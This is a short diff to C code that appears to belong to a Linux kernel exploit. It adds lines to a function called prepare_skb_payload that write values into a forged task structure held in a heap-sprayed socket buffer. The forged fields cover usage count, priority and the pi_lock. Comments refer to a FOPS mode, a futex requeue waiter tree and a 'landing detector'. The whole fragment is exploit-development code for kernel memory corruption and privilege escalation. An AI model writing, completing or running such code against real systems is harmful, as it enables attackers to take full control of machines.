@@ -707,6 +707,12 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
 
     put32(p, LOCK_OFF + 0x00, 0);
+    /* unconditional fake_task survival paints (k40 finding #11: these
+     * must be painted in FOPS mode too, before the mode branch) */
+    put32(p, FAKE_TASK_OFF + FAKE_TASK_USAGE_OFF, 0x100);
+    put32(p, FAKE_TASK_OFF + FAKE_TASK_PRIO_OFF, FAKE_TASK_PRIO);
+    put32(p, FAKE_TASK_OFF + FAKE_TASK_NORMAL_PRIO_OFF, FAKE_TASK_PRIO);
+    put32(p, FAKE_TASK_OFF + FAKE_TASK_PI_LOCK_OFF, 0);
     /* SLIDE_PROBE=nullwake: landing detector. Tree populated with W0
      * (prio 110 outranks the painted waiter's 120 so W0 stays top after
      * the requeue) but no owner: [9] then wakes the new top's task.
